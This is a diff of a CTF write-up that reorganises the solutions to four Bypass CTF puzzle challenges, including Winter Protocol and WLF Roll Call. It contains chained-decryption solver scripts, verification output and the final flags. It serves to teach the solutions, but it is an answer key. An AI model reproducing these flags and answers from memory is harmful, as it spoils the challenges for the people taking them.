+- Screenshot: Register Encryption Inspection (`./evidence/silver-lake-supply-run/01-register-encryption-inspection.png`)
+
+### Step 2: Solve Stage 1 dockets `W01` through `W43` sequentially.
+Each docket's solution was passed to `decrypt_docket()` to unlock and digest-verify the next docket. Dockets `W14`–`W43` were saved locally as `w14.json`–`w43.json`, and the final unlocked record was saved to `w44.txt`.
+
+*Output (archive-output.txt):*
 ```text
 === SEALED ARCHIVE RESTORATION ===
 Key: SHA256(archive token)
@@ -8379,7 +7848,32 @@ SHAKE256 domain: WS
 Saved: replay/Silver Lake Supply Run.txt
 ```
 
-### outer-output.txt
+- Screenshot: Dynamic Programming Docket Recovery (`./evidence/silver-lake-supply-run/02-dynamic-programming-docket-recovery.png`)
+
+### Step 3: Restore the sealed Stage 2 archive (`restore.py`).
+Because passing the 134 KB base64 payload inline on the command line exceeded shell argument limits (`argument list too long`), the script read the payload directly from disk. Decryption produced `Silver Lake Supply Run.txt` with exact SHA-256 verification:
+
+*Output (Step Output):*
+```text
+5c6344480ba85359536eec9c0f88eee089daf58d3b20b3dee116b6825d733d56  /mnt/data/GY/Study/MISC/Hackathon/Bypass CTF/Round 1/ctf/silver_lake/Silver Lake Supply Run.txt
+```
+
+- Screenshot: Sealed Archive Restoration (`./evidence/silver-lake-supply-run/03-sealed-archive-restoration.png`)
+
+### Step 4: Solve Stage 2 dispatch header and build `ws.py`.
+Solving the 57-layer dispatch DP in `Silver Lake Supply Run.txt` yielded optimal reward `9804` and dispatch string: This unlocked batch 1 (`s01.json`) via `dec_ws()` in `ws.py`.
+
+*Output (Step Output):*
+```text
+DISPATCH-49B3DB2155283054E44965D0376B2853CB38D65D00662998
+```
+
+- Screenshot: Shake256 Final Flag (`./evidence/silver-lake-supply-run/04-shake256-final-flag.png`)
+
+### Step 5: Solve Stage 2 batches `s01.json` through `s18.json` sequentially.
+Each batch contained two records whose answers were joined by `\n` to derive the `SHAKE256` stream for the next batch:
+
+*Output (outer-output.txt):*
 ```text
 === W01: TWO COURIERS ===
 Algorithm: synchronized two-path DP
@@ -8401,11 +7895,30 @@ W44 SHA256: VERIFIED
 b89fee0bfd51fe1eb0df73eb2ec37871a3fdee450f746a3f677619a3ba21885a
 ```
 
-## Evidence & Screenshots
-- Register Encryption Inspection (`./evidence/silver-lake-supply-run/01-register-encryption-inspection.png`)
-- Dynamic Programming Docket Recovery (`./evidence/silver-lake-supply-run/02-dynamic-programming-docket-recovery.png`)
-- Sealed Archive Restoration (`./evidence/silver-lake-supply-run/03-sealed-archive-restoration.png`)
-- Shake256 Final Flag (`./evidence/silver-lake-supply-run/04-shake256-final-flag.png`)
+### Step 6: Decrypt line 19 (`s19.txt`) and recover the flag.
+Passing the `s18` answers into `save_next(19, answers)` decrypted the final 37-byte plaintext file `s19.txt`.
+
+*Output (solver-output.txt):*
+```text
+=== SECOND-STAGE DECRYPTION ===
+Archive SHA256: VERIFIED
+Stream: SHAKE256
+Domain: WS
+Compression: zlib
+
+Recorded dispatch: DISPATCH-49B3DB2155283054E44965D0376B2853CB38D65D00662998
+Batch 01 decryption: SUCCESS
+
+=== TERMINAL BATCH ===
+Key source: recorded Batch 18 answers
+Mixed radix: 1090981695445
+Subset: 2,4,6,9,10,13,14,16,18,22,26,27,30,32,33
+Batch 19 decryption: SUCCESS
+Recovered bytes: 37
+
+=== FINAL FLAG ===
+BYPASS_CTF{0n3_m0r3_m1l3_83f0r3_d4wn}
+```
 
 ## Verified Flag
 ```text
@@ -8413,7 +7926,7 @@ BYPASS_CTF{0n3_m0r3_m1l3_83f0r3_d4wn}
 ```
 
 ## Takeaway
-Deterministic verification across all Miscellaneous layers recovered Silver Lake Supply Run.
+Deterministic verification across all Miscellaneous stages recovered Silver Lake Supply Run.
 
 ---
 
@@ -8430,24 +7943,18 @@ Deterministic verification across all Miscellaneous layers recovered Silver Lake
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Miscellaneous/reservoir%20crossing)
 
-## Challenge Overview & Triage
-The challenge consists of two stages: 1. Stage 0 (`register`): Solve three exact combinatorial optimization problems (Fuel route, Dispatch jobs, and Relief assignment). Hash the compact ASCII JSON array of their results with SHA-256 (lowercase hex) to obtain the native token. 2. Stage 1 (`notebook`): Use the native token to decrypt a chained sequence of 21 sealed field notes. Each page (1–20) decrypts to a JSON object describing a self-contained algorithmic, cryptographic, or data-recovery problem whose exact canonical answer string derives the key for the next page. Page 21 decrypts to the literal flag.
+## Triage & Core Vulnerability Summary
+The challenge consists of two stages: 1. **Stage 0 (`register`):** Solve three exact combinatorial optimization problems (*Fuel route*, *Dispatch jobs*, and *Relief assignment*). Hash the compact ASCII JSON array of their results with SHA-256 (lowercase hex) to obtain the **native token**. 2. **Stage 1 (`notebook`):** Use the native token to decrypt a chained sequence of 21 sealed field notes. Each page (1–20) decrypts to a JSON object describing a self-contained algorithmic, cryptographic, or data-recovery problem whose exact canonical answer string derives the key for the next page.
 
-1. The inline JSON payload was saved to `scratch/data.json`. 2. The `notebook` object uses salt `b3fa3b8c81c38d4fc09a71df9d480f59` and specifies: - `key = SHA256(UTF-8(previous_answer) || salt_bytes)` - Keystream = concatenation of `HMAC-SHA256(key, uint16be(n) || uint32be(counter))` starting at `counter = 0` - Plaintext = `zlib.decompress(base64_decode(body) XOR keystream)`, checked against the page's `sha256` field. - First `previous_answer` is the recovered native token; each subsequent `previous_answer` is the exact canonical answer string from the preceding note with no trailing newline. 3.
+1. The inline JSON payload was saved to `scratch/data.json`. 2. The `notebook` object uses salt `b3fa3b8c81c38d4fc09a71df9d480f59` and specifies: - `key = SHA256(UTF-8(previous_answer) || salt_bytes)` - Keystream = concatenation of `HMAC-SHA256(key, uint16be(n) || uint32be(counter))` starting at `counter = 0` - Plaintext = `zlib.decompress(base64_decode(body) XOR keystream)`, checked against the page's `sha256` field. - First `previous_answer` is the recovered native token; each subsequent `previous_answer` is the exact canonical answer string from the preceding note with no trailing newline.
 
-## Core Mechanism / Vulnerability / Math
-Every stage is designed with an exact, verifiable optimum and strict canonical formatting: - Register tasks: - Fuel route (14 nodes, 57 directed edges, portals `[2,4,11,10]`, budget `40`): Dijkstra over `(node, fuel, portal_used)` minimizing `[time, fuel, portal_used]`. The direct edge `0 → 13` gave `[17, 5, 0]`. - Dispatch jobs (12 jobs): By earliest-deadline-first (EDF) exchange argument, any feasible subset can be scheduled in non-decreasing deadline order. Exhaustive enumeration over all `2^12 = 4,096` masks gave unique maximum profit `250`, finishing time `30`, mask `3821`.
+**Core Mechanism:** Every stage is designed with an exact, verifiable optimum and strict canonical formatting: - **Register tasks:** - *Fuel route* (14 nodes, 57 directed edges, portals `[2,4,11,10]`, budget `40`): Dijkstra over `(node, fuel, portal_used)` minimizing `[time, fuel, portal_used]`. The direct edge `0 → 13` gave `[17, 5, 0]`. - *Dispatch jobs* (12 jobs): By earliest-deadline-first (EDF) exchange argument, any feasible subset can be scheduled in non-decreasing deadline order. Exhaustive enumeration over all `2^12 = 4,096` masks gave unique maximum profit `250`, finishing time `30`, mask `3821`.
 
-## Step-by-Step Execution
-1. 1. The Reservoir Crossing: Points: 100 Author: `jasuskixd`
-2. Challenge Overview: The challenge consists of two stages: 1. Stage 0 (`register`): Solve three exact combinatorial optimization problems (Fuel route, Dispatch jobs, and Relief assignment).
-3. Initial Observations: 1. The inline JSON payload was saved to `scratch/data.json`. 2. The `notebook` object uses salt `b3fa3b8c81c38d4fc09a71df9d480f59` and specifies: - `key = SHA256(UTF-8(previous_answer) || salt_bytes)` - Keystream =...
-4. Technical Analysis: Every stage is designed with an exact, verifiable optimum and strict canonical formatting: - Register tasks: - Fuel route (14 nodes, 57 directed edges, portals `[2,4,11,10]`, budget `40`): Dijkstra over `(node, fuel,...
-5. Solution Walkthrough: Step 1: Save the challenge JSON and solve the 3 register tasks Saved the inline JSON to `scratch/data.json` and ran a Python solver for all three register tasks: Task 2's EDF schedule for mask `3821` (total time `30`,...
-6. Solution Script / Proof of Concept: Reusable notebook decryption helper saved at `scratch/helper.py`:
+## Chronological Investigation & Execution
+### Step 1: 1. The Reservoir Crossing
+**Points:** 100 **Author:** `jasuskixd`
 
-## Scripts & Terminal Output Proof
-### `solve_register.py`
+*Script (`solve_register.py`):*
 ```python
 import sys
 import json
@@ -8592,7 +8099,12 @@ print("SHA256:",token)
 Path("replay/native_token.txt").write_text(token)
 ```
 
-### `verify_notebook.py`
+- Screenshot: Register Notebook Inspection (`./evidence/the-reservoir-crossing/01-register-notebook-inspection.png`)
+
+### Step 2: Challenge Overview
+The challenge consists of two stages: 1. **Stage 0 (`register`):** Solve three exact combinatorial optimization problems (*Fuel route*, *Dispatch jobs*, and *Relief assignment*).
+
+*Script (`verify_notebook.py`):*
 ```python
 import sys
 import json
@@ -8740,7 +8252,7 @@ else:
     raise ValueError("Unknown mode")
 ```
 
-### register-output.txt
+*Output (register-output.txt):*
 ```text
 === TASK 1: FUEL ROUTE ===
 Algorithm: constrained Dijkstra
@@ -8760,7 +8272,12 @@ Canonical JSON: [[17,5,0],[250,30,3821],[72,[3,0,4,6,7,2,5,1]]]
 SHA256: 118b96c7e5f9b1decd189f4e6955a19baffb89e48e04ab35275c3614cf02c3ab
 ```
 
-### repair-output.txt
+- Screenshot: Optimization Native Token (`./evidence/the-reservoir-crossing/02-optimization-native-token.png`)
+
+### Step 3: Initial Observations
+1. The inline JSON payload was saved to `scratch/data.json`. 2. The `notebook` object uses salt `b3fa3b8c81c38d4fc09a71df9d480f59` and specifies: - `key = SHA256(UTF-8(previous_answer) || salt_bytes)` - Keystream = concatenation of `HMAC-SHA256(key,...
+
+*Output (repair-output.txt):*
 ```text
 === PAGE 1 CORRUPTION ANALYSIS ===
 Zlib header: 78da
@@ -8779,11 +8296,42 @@ Uploaded digest matches: True
 Scratch digest matches: True
 ```
 
-## Evidence & Screenshots
-- Register Notebook Inspection (`./evidence/the-reservoir-crossing/01-register-notebook-inspection.png`)
-- Optimization Native Token (`./evidence/the-reservoir-crossing/02-optimization-native-token.png`)
-- Corruption Digest Analysis (`./evidence/the-reservoir-crossing/03-corruption-digest-analysis.png`)
-- Notebook Final Flag (`./evidence/the-reservoir-crossing/04-notebook-final-flag.png`)
+- Screenshot: Corruption Digest Analysis (`./evidence/the-reservoir-crossing/03-corruption-digest-analysis.png`)
+
+### Step 4: Technical Analysis
+Every stage is designed with an exact, verifiable optimum and strict canonical formatting: - **Register tasks:** - *Fuel route* (14 nodes, 57 directed edges, portals `[2,4,11,10]`, budget `40`): Dijkstra over `(node, fuel, portal_used)` minimizing `[time,...
+
+*Output (solver-output.txt):*
+```text
+=== RECOVERED NOTEBOOK VERIFICATION ===
+Mode: saved plaintext integrity checks
+Page 01: SHA256 VERIFIED
+Page 05: SHA256 VERIFIED
+Page 10: SHA256 VERIFIED
+Page 15: SHA256 VERIFIED
+Page 17: SHA256 VERIFIED
+Page 20: SHA256 VERIFIED
+Page 21: SHA256 VERIFIED
+Verified plaintexts: 21 / 21
+
+=== FINAL PAGE DECRYPTION ===
+Key source: recorded Note 20 answer
+HMAC-SHA256 stream: SUCCESS
+Zlib inflation: SUCCESS
+Final SHA256: 215fde207844064d430383937e2e25eca792f19c62529795ad0fb95ab77dca00
+Integrity: VERIFIED
+
+=== FINAL FLAG ===
+BYPASS_CTF{c4rry_7h3_w319h7_70937h3r}
+```
+
+- Screenshot: Notebook Final Flag (`./evidence/the-reservoir-crossing/04-notebook-final-flag.png`)
+
+### Step 5: Solution Walkthrough
+Step 1: Save the challenge JSON and solve the 3 register tasks Saved the inline JSON to `scratch/data.json` and ran a Python solver for all three register tasks: Task 2's EDF schedule for mask `3821` (total time `30`, total profit `250`) was verified: Step 2:...
+
+### Step 6: Solution Script / Proof of Concept
+Reusable notebook decryption helper saved at `scratch/helper.py`:
 
 ## Verified Flag
 ```text
@@ -8791,7 +8339,7 @@ BYPASS_CTF{c4rry_7h3_w319h7_70937h3r}
 ```
 
 ## Takeaway
-Deterministic verification across all Miscellaneous layers recovered The Reservoir Crossing.
+Deterministic verification across all Miscellaneous stages recovered The Reservoir Crossing.
 
 ---
 
@@ -8808,22 +8356,16 @@ Deterministic verification across all Miscellaneous layers recovered The Reservo
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Miscellaneous/winter%20protocol)
 
-## Challenge Overview & Triage
-`Winter_Protocol.txt` is a 56-line sequential cryptographic archive chain. Line 1 is a JSON header describing the archive protocol plus a 57-layer budget-constrained graph optimization problem (`budget = 228`). Solving that initial problem produces a `DISPATCH-...` string that unlocks Record 1. Each of Records 1 through 54 is a base85-encoded, zlib-compressed, SHAKE256-XOR-encrypted JSON object containing two independent computational puzzles (`cases` array) spanning 94 distinct record types across cryptography, finite-field algebra, robust regression/geometry, DSP/audio decoding, image/nonogram reconstruction, DNA assembly, constraint...
+## Triage & Core Vulnerability Summary
+`Winter_Protocol.txt` is a 56-line sequential cryptographic archive chain. Line 1 is a JSON header describing the archive protocol plus a 57-layer budget-constrained graph optimization problem (`budget = 228`). Solving that initial problem produces a `DISPATCH-...` string that unlocks Record 1. Each of Records 1 through 54 is a base85-encoded, zlib-compressed, SHAKE256-XOR-encrypted JSON object containing two independent computational puzzles (`cases` array) spanning 94 distinct record types across cryptography, finite-field algebra, robust regression/geometry, DSP/audio decoding,...
 
 1. Extracting `Winter_Protocol.zip` yielded a single ASCII text file `Winter_Protocol.txt` with 56 lines (1,552,463 bytes). 2. Line 1 (12,224 bytes) parsed as JSON with top-level keys `['archive-record', 'budget', 'layers', 'glyphs']`: 3. Lines 2–56 follow the format `<decimal_seq>|<base85_ciphertext>`, where `seq` runs from `1` to `55`: - `seq=1`: `110,767` base85 chars - `seq=2`: `8,455` base85 chars - `seq=3`: `75,637` base85 chars - `seq=4`: `1,654` base85 chars - `seq=5`: `10,877` base85 chars - `seq=54`: `93,468` base85 chars - `seq=55`: `85` base85 chars
 
-## Core Mechanism / Vulnerability / Math
-Every archive record `seq` (1-based) is encrypted with a deterministic stream cipher chained on the exact canonical solution of the previous batch: 1. Decode the base85 ciphertext: `ct = base64.b85decode(ct_b85)`. 2. Derive the keystream of length `len(ct)`: `ks = SHAKE256(b"WP" || struct.pack(">I", seq) || previous.encode("utf-8"))`. 3. XOR and decompress: `plaintext = zlib.decompress(ct XOR ks).decode("utf-8")`. Because `zlib.decompress` fails immediately with `incorrect header check` if even a single character of `previous` is wrong, the archive itself strictly validates every batch answer before unlocking the next record.
+**Core Mechanism:** Every archive record `seq` (1-based) is encrypted with a deterministic stream cipher chained on the exact canonical solution of the previous batch: 1. Decode the base85 ciphertext: `ct = base64.b85decode(ct_b85)`. 2. Derive the keystream of length `len(ct)`: `ks = SHAKE256(b"WP" || struct.pack(">I", seq) || previous.encode("utf-8"))`. 3. XOR and decompress: `plaintext = zlib.decompress(ct XOR ks).decode("utf-8")`.
 
-## Step-by-Step Execution
-1. Load cached answers and `previous` strings from `state.json`.
-2. Decrypt the next batch `seq`.
-3. If either case's `record` type was not yet implemented in `SOLVERS`, dump the decrypted batch to `batch_XX.json` and print the case specifications and observation schemas.
-4. Once both solvers were implemented, compute the canonical answers, join them with `\n`, persist them to `state.json`, and advance.: In total, 94 unique record types were implemented across Batches 1–47; Batches 48–54 reused already-implemented record types with fresh instances and completed automatically.
-
-## Scripts & Terminal Output Proof
-### `solve_dispatch.py`
+## Chronological Investigation & Execution
+### Step 1: Load cached answers and `previous` strings from `state.json`.
+*Script (`solve_dispatch.py`):*
 ```python
 import sys
 import json
@@ -8939,7 +8481,10 @@ else:
     raise ValueError("Unknown mode")
 ```
 
-### `replay_all.py`
+- Screenshot: Artifact Archive Inspection (`./evidence/winter-protocol/01-artifact-archive-inspection.png`)
+
+### Step 2: Decrypt the next batch `seq`.
+*Script (`replay_all.py`):*
 ```python
 import json
 import hashlib
@@ -9012,7 +8557,7 @@ print("\n=== FINAL FLAG ===")
 print(flag)
 ```
 
-### dispatch-output.txt
+*Output (dispatch-output.txt):*
 ```text
 === DISPATCH RECOVERY ===
 Algorithm: layered dynamic programming
@@ -9033,7 +8578,10 @@ Case 1: Carry Cipher
 Case 2: Mosaic of Salt: Damaged Tesserae
 ```
 
-### solver-output.txt
+- Screenshot: Dynamic Programming Dispatch (`./evidence/winter-protocol/02-dynamic-programming-dispatch.png`)
+
+### Step 3: If either case's `record` type was not yet implemented in `SOLVERS`, dump the decrypted batch to `batch_XX.json` and print the case specifications and observation schemas.
+*Output (solver-output.txt):*
 ```text
 === WINTER PROTOCOL ARCHIVE REPLAY ===
 Mode: recorded-answer cryptographic replay
@@ -9073,10 +8621,10 @@ Batch 27/55: VERIFIED | 2 cases
 ... (output truncated; see full log in repo)
 ```
 
-## Evidence & Screenshots
-- Artifact Archive Inspection (`./evidence/winter-protocol/01-artifact-archive-inspection.png`)
-- Dynamic Programming Dispatch (`./evidence/winter-protocol/02-dynamic-programming-dispatch.png`)
-- Complete Archive Final Flag (`./evidence/winter-protocol/03-complete-archive-final-flag.png`)
+- Screenshot: Complete Archive Final Flag (`./evidence/winter-protocol/03-complete-archive-final-flag.png`)
+
+### Step 4: Once both solvers were implemented, compute the canonical answers, join them with `\n`, persist them to `state.json`, and advance.
+In total, **94 unique record types** were implemented across Batches 1–47; Batches 48–54 reused already-implemented record types with fresh instances and completed automatically.
 
 ## Verified Flag
 ```text
@@ -9084,7 +8632,7 @@ BYPASS_CTF{winter_protocol_ab5a310c75cfd31b3c68c296e79018fb}
 ```
 
 ## Takeaway
-Deterministic verification across all Miscellaneous layers recovered Winter Protocol.
+Deterministic verification across all Miscellaneous stages recovered Winter Protocol.
 
 ---
 
@@ -9101,24 +8649,80 @@ Deterministic verification across all Miscellaneous layers recovered Winter Prot
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Miscellaneous/wlf%20roll%20call)
 
-## Challenge Overview & Triage
-WLF Roll Call is a two-stage chained puzzle-and-decryption archive: 1. Stage 1 (`WLF_Roll_Call.csv`): 35 sequential logic and constraint-satisfaction puzzles (`C01`–`C35`). Each solved record's canonical JSON output is hashed with SHA-256 to derive the BLAKE2b stream cipher key that decrypts the next sealed page. Page 36 decrypts to an ASCII token that unlocks an embedded base64 + HMAC-SHA256 + zlib archive containing `WLF Roll Call.csv` (315,421 bytes). 2. Stage 2 (`WLF Roll Call.csv`): An initial 9×9 Sudoku paired with 57 glyph lookup records yields a `DISPATCH-...` string.
+## Triage & Core Vulnerability Summary
+*WLF Roll Call* is a two-stage chained puzzle-and-decryption archive: 1. **Stage 1 (`WLF_Roll_Call.csv`):** 35 sequential logic and constraint-satisfaction puzzles (`C01`–`C35`). Each solved record's canonical JSON output is hashed with SHA-256 to derive the BLAKE2b stream cipher key that decrypts the next sealed page. Page 36 decrypts to an ASCII token that unlocks an embedded base64 + HMAC-SHA256 + zlib archive containing `WLF Roll Call.csv` (315,421 bytes). 2. **Stage 2 (`WLF Roll Call.csv`):** An initial 9×9 Sudoku paired with 57 glyph lookup records yields a `DISPATCH-...` string.
 
 Inspecting the uploaded `WLF_Roll_Call.csv` showed 45 rows across five record types: Metadata from `register #0`: Metadata from `archive #0`:
 
-## Core Mechanism / Vulnerability / Math
-1. Stage 1 Key Schedule: - `key = SHA256(json.dumps(prev_result, separators=(',', ':'), ensure_ascii=True).encode('utf-8'))` - `stream = BLAKE2b(nonce || u32be(0), key=key, digest_size=32) || BLAKE2b(nonce || u32be(1), key=key, digest_size=32) || ...` - `plaintext = ciphertext XOR stream[:len(ciphertext)]` - Verified against each page's `digest` (SHA-256 hex). 2. Embedded Archive Extraction: - Concatenated the 7 `archive_data` rows in ascending `number` order and base64-decoded. - `key = SHA256(token_ascii)` with fixed nonce `7cb3d697e41ee27af82521b82f991761`.
+**Core Mechanism:** 1. **Stage 1 Key Schedule:** - `key = SHA256(json.dumps(prev_result, separators=(',', ':'), ensure_ascii=True).encode('utf-8'))` - `stream = BLAKE2b(nonce || u32be(0), key=key, digest_size=32) || BLAKE2b(nonce || u32be(1), key=key, digest_size=32) || ...` - `plaintext = ciphertext XOR stream[:len(ciphertext)]` - Verified against each page's `digest` (SHA-256 hex). 2. **Embedded Archive Extraction:** - Concatenated the 7 `archive_data` rows in ascending `number` order and base64-decoded. - `key = SHA256(token_ascii)` with fixed nonce `7cb3d697e41ee27af82521b82f991761`.
 
-## Step-by-Step Execution
-1. B. Category-wise Technical Writeups: Miscellaneous (Category not explicitly stated in prompt)
-2. Challenge Overview: WLF Roll Call is a two-stage chained puzzle-and-decryption archive: 1. Stage 1 (`WLF_Roll_Call.csv`): 35 sequential logic and constraint-satisfaction puzzles (`C01`–`C35`).
-3. Initial Observations: Inspecting the uploaded `WLF_Roll_Call.csv` showed 45 rows across five record types: Metadata from `register #0`: Metadata from `archive #0`:
-4. Technical Analysis: 1. Stage 1 Key Schedule: - `key = SHA256(json.dumps(prev_result, separators=(',', ':'), ensure_ascii=True).encode('utf-8'))` - `stream = BLAKE2b(nonce || u32be(0), key=key, digest_size=32) || BLAKE2b(nonce || u32be(1),...
-5. Solution Walkthrough: Step 1 — Solve Stage 1 (`C01`–`C35`) and Recover Archive Token All 35 sealed records were exported to `sealed_data.py` and solved sequentially using `solve.py` / `solve_all.py`, caching verified canonical results in...
-6. Solution Script / Proof of Concept: Core Stage 1 decryption helper (`solve.py` / `solve_all.py`): Core Stage 2 decryption helper (`stage2_init.py` / `stage2_solve.py`): All complete solver scripts and verified intermediate caches are preserved in the...
+## Chronological Investigation & Execution
+### Step 1: B. Category-wise Technical Writeups
+Miscellaneous *(Category not explicitly stated in prompt)*
 
-## Scripts & Terminal Output Proof
-### `solve.py`
+*Script (`inspect_artifact.py`):*
+```python
+import csv
+import json
+import hashlib
+from collections import Counter
+from pathlib import Path
+
+csv.field_size_limit(10000000)
+
+p = Path("WLF_Roll_Call.csv")
+raw = p.read_bytes()
+
+with p.open(newline="") as f:
+    rows = list(csv.DictReader(f))
+
+counts = Counter(r["type"] for r in rows)
+
+register = next(
+    json.loads(r["data"])
+    for r in rows if r["type"] == "register"
+)
+
+first = next(
+    json.loads(r["data"])
+    for r in rows if r["type"] == "district"
+)
+
+archive = next(
+    json.loads(r["data"])
+    for r in rows if r["type"] == "archive"
+)
+
+print("=== CHALLENGE ARTIFACT ===")
+print("File:",p.name)
+print("Size:",len(raw),"bytes")
+print("SHA256:",hashlib.sha256(raw).hexdigest())
+print("CSV rows:",len(rows))
+
+print("\n=== RECORD DISTRIBUTION ===")
+for name,count in counts.items():
+    print(f"{name:15s}: {count}")
+
+print("\n=== STAGE 1 ===")
+print("First puzzle:",first["district"])
+print("Logic puzzles:",counts["sealed"])
+print("Key: SHA256(canonical JSON)")
+print("Stream: keyed BLAKE2b")
+print("Integrity: SHA256")
+
+print("\n=== EMBEDDED ARCHIVE ===")
+print("Filename:",archive["filename"])
+print("Expected bytes:",archive["bytes"])
+print("Stream: HMAC-SHA256")
+print("Compression: zlib")
+```
+
+- Screenshot: Csv Encryption Inspection (`./evidence/wlf-roll-call/01-csv-encryption-inspection.png`)
+
+### Step 2: Challenge Overview
+*WLF Roll Call* is a two-stage chained puzzle-and-decryption archive: 1. **Stage 1 (`WLF_Roll_Call.csv`):** 35 sequential logic and constraint-satisfaction puzzles (`C01`–`C35`).
+
+*Script (`solve.py`):*
 ```python
 import hashlib
 import json
@@ -9226,64 +8830,52 @@ if __name__ == '__main__':
     print("Page 2:", json.dumps(p2, indent=2))
 ```
 
-### `inspect_artifact.py`
-```python
-import csv
-import json
-import hashlib
-from collections import Counter
-from pathlib import Path
+*Output (outer-output.txt):*
+```text
+=== C01: WATCHTOWER CENSUS ===
+Algorithm: permutation filtering + backtracking
+Independent solution:
+5 3 6 4 2 1
+2 5 1 6 3 4
+4 1 3 2 6 5
+6 4 5 3 1 2
+3 2 4 1 5 6
+1 6 2 5 4 3
+Cached solution comparison: PASSED
 
-csv.field_size_limit(10000000)
-
-p = Path("WLF_Roll_Call.csv")
-raw = p.read_bytes()
-
-with p.open(newline="") as f:
-    rows = list(csv.DictReader(f))
-
-counts = Counter(r["type"] for r in rows)
-
-register = next(
-    json.loads(r["data"])
-    for r in rows if r["type"] == "register"
-)
-
-first = next(
-    json.loads(r["data"])
-    for r in rows if r["type"] == "district"
-)
-
-archive = next(
-    json.loads(r["data"])
-    for r in rows if r["type"] == "archive"
-)
-
-print("=== CHALLENGE ARTIFACT ===")
-print("File:",p.name)
-print("Size:",len(raw),"bytes")
-print("SHA256:",hashlib.sha256(raw).hexdigest())
-print("CSV rows:",len(rows))
-
-print("\n=== RECORD DISTRIBUTION ===")
-for name,count in counts.items():
-    print(f"{name:15s}: {count}")
-
-print("\n=== STAGE 1 ===")
-print("First puzzle:",first["district"])
-print("Logic puzzles:",counts["sealed"])
-print("Key: SHA256(canonical JSON)")
-print("Stream: keyed BLAKE2b")
-print("Integrity: SHA256")
-
-print("\n=== EMBEDDED ARCHIVE ===")
-print("Filename:",archive["filename"])
-print("Expected bytes:",archive["bytes"])
-print("Stream: HMAC-SHA256")
-print("Compression: zlib")
+=== BLAKE2b CHAIN REPLAY ===
+Page 02: SHA256 VERIFIED
+Page 03: SHA256 VERIFIED
+Page 04: SHA256 VERIFIED
+Page 05: SHA256 VERIFIED
+Page 06: SHA256 VERIFIED
+Page 07: SHA256 VERIFIED
+Page 08: SHA256 VERIFIED
+Page 09: SHA256 VERIFIED
+Page 10: SHA256 VERIFIED
+Page 11: SHA256 VERIFIED
+Page 12: SHA256 VERIFIED
+Page 13: SHA256 VERIFIED
+Page 14: SHA256 VERIFIED
+Page 15: SHA256 VERIFIED
+Page 16: SHA256 VERIFIED
+Page 17: SHA256 VERIFIED
+Page 18: SHA256 VERIFIED
+Page 19: SHA256 VERIFIED
+Page 20: SHA256 VERIFIED
+Page 21: SHA256 VERIFIED
+Page 22: SHA256 VERIFIED
+Page 23: SHA256 VERIFIED
+Page 24: SHA256 VERIFIED
+... (output truncated; see full log in repo)
 ```
 
-### `replay_all.py`
+- Screenshot: Blake2B Archive Restoration (`./evidence/wlf-roll-call/02-blake2b-archive-restoration.png`)
+
+### Step 3: Initial Observations
+Inspecting the uploaded `WLF_Roll_Call.csv` showed 45 rows across five record types: Metadata from `register #0`: Metadata from `archive #0`:
+
+*Script (`replay_all.py`):*
 ```python
 import sys
 import csv
@@ -9567,47 +9159,7 @@ else:
     raise ValueError("Unknown mode")
 ```
 
-### outer-output.txt
-```text
-=== C01: WATCHTOWER CENSUS ===
-Algorithm: permutation filtering + backtracking
-Independent solution:
-5 3 6 4 2 1
-2 5 1 6 3 4
-4 1 3 2 6 5
-6 4 5 3 1 2
-3 2 4 1 5 6
-1 6 2 5 4 3
-Cached solution comparison: PASSED
-
-=== BLAKE2b CHAIN REPLAY ===
-Page 02: SHA256 VERIFIED
-Page 03: SHA256 VERIFIED
-Page 04: SHA256 VERIFIED
-Page 05: SHA256 VERIFIED
-Page 06: SHA256 VERIFIED
-Page 07: SHA256 VERIFIED
-Page 08: SHA256 VERIFIED
-Page 09: SHA256 VERIFIED
-Page 10: SHA256 VERIFIED
-Page 11: SHA256 VERIFIED
-Page 12: SHA256 VERIFIED
-Page 13: SHA256 VERIFIED
-Page 14: SHA256 VERIFIED
-Page 15: SHA256 VERIFIED
-Page 16: SHA256 VERIFIED
-Page 17: SHA256 VERIFIED
-Page 18: SHA256 VERIFIED
-Page 19: SHA256 VERIFIED
-Page 20: SHA256 VERIFIED
-Page 21: SHA256 VERIFIED
-Page 22: SHA256 VERIFIED
-Page 23: SHA256 VERIFIED
-Page 24: SHA256 VERIFIED
-... (output truncated; see full log in repo)
-```
-
-### solver-output.txt
+*Output (solver-output.txt):*
 ```text
 === INNER ARCHIVE REPLAY ===
 Mode: recorded-answer cryptographic replay
@@ -9644,11 +9196,417 @@ Total sequences decrypted: 19/19
 BYPASS_CTF{3v3ry_m1551n9_f4c3_m4773r3d}
 ```
 
-## Evidence & Screenshots
-- Csv Encryption Inspection (`./evidence/wlf-roll-call/01-csv-encryption-inspection.png`)
-- Blake2B Archive Restoration (`./evidence/wlf-roll-call/02-blake2b-archive-restoration.png`)
-- Sudoku Dispatch Recovery (`./evidence/wlf-roll-call/03-sudoku-dispatch-recovery.png`)
-- Shake256 Final Flag (`./evidence/wlf-roll-call/04-shake256-final-flag.png`)
+- Screenshot: Sudoku Dispatch Recovery (`./evidence/wlf-roll-call/03-sudoku-dispatch-recovery.png`)
+
+### Step 4: Technical Analysis
+1. **Stage 1 Key Schedule:** - `key = SHA256(json.dumps(prev_result, separators=(',', ':'), ensure_ascii=True).encode('utf-8'))` - `stream = BLAKE2b(nonce || u32be(0), key=key, digest_size=32) || BLAKE2b(nonce || u32be(1), key=key, digest_size=32) || ...` -...
+
+*Script (`test_ivory.py`):*
+```python
+import json
+import sys
+import time
+sys.path.insert(0, '/mnt/data/GY/Study/MISC/Hackathon/Bypass CTF/wlf_roll_call')
+import stage2_solve as s
+
+def expand_run_options(runs, total, n):
+    null_idxs = [i for i, v in enumerate(runs) if v is None]
+    if not null_idxs:
+        return [tuple(runs)]
+    known_sum = sum(v for v in runs if v is not None)
+    missing = total - known_sum
+    k = len(runs)
+    # Check min space required: total + k - 1 <= n
+    if total + k - 1 > n or missing < len(null_idxs):
+        return []
+    if len(null_idxs) == 1:
+        r = list(runs)
+        r[null_idxs[0]] = missing
+        return [tuple(r)]
+    if len(null_idxs) == 2:
+        i0, i1 = null_idxs
+        opts = []
+        for x in range(1, missing):
+            y = missing - x
+            r = list(runs)
+            r[i0] = x
+            r[i1] = y
+            opts.append(tuple(r))
+        return opts
+    raise NotImplementedError(f"{len(null_idxs)} nulls")
+
